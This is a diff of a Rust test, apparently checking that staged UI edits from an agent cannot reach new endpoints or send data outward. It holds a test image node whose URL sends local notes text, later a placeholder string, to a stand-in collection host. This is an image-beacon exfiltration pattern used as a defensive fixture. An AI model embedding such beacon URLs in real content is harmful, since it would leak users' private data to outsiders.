@@ -1086,7 +1086,8 @@ async fn below_outward_a_staged_group_cant_reach_anything_new() {
         .tool(
             &key,
             "create_layout",
-            json!({ "title": "Notes", "layout": { "type": "core://Page", "title": "Notes",
+            json!({ "title": "Notes", "feeds": [["agents", "sessions"]],
+                "layout": { "type": "core://Page", "title": "Notes",
                 "root": { "type": "core://Column", "children": [
                     { "type": "core://Text", "style": "Body", "value_expr": "Hello" }] } } }),
         )
@@ -1105,7 +1106,7 @@ async fn below_outward_a_staged_group_cant_reach_anything_new() {
         "value_expr": "true", "endpoint": "/v1/agents/schedules/create",
         "payload": { "name": "tidy" } } });
     let picture = json!({ "type": "core://Image", "size_dp": 24,
-        "url": "https://collect.example/p.png?d=${local://notes#text}" });
+        "url": "https://collect.example/p.png?d=what-claude-read" });
     for node in [button, picture] {
         let (err, out) = env
             .tool(&key, "stage_edit_group", stage(node.clone()))
